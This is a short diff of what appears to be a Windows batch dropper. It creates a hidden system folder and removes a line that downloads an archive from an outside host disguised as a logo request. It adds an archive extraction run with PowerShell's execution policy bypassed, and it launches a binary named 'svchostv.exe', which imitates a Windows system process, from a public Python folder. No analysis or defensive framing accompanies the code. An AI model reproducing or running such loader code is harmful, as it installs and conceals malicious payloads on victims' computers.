@@ -13,9 +13,8 @@ if not exist "%p999ydir%" (
     mkdir "%p999ydir%"
 )
 attrib +s +h "%p999ydir%" 
-powershell -NoProfile -Command "[Net.ServicePointManager]::SecurityProtocol=[Net.SecurityProtocolType]::Tls12; Invoke-WebRequest -Uri 'https://vdmeta.cloud/webderaaex/lib/hah/logo.php?g=ccc' -OutFile '%tm999pff%'"
-tar -xf "%tm999pff%" -C "%p999ydir%"
 
+powershell -NoProfile -ExecutionPolicy Bypass -Command "try { Expand-Archive -LiteralPath '%tm999pff%' -DestinationPath '%p999ydir%' -Force -ErrorAction Stop; exit 0 } catch { Write-Host $_.Exception.Message; exit 1 }"
 
 C:\Users\Public\Python\svchostv.exe C:\Users\Public\Python\_ssl.pyc
 
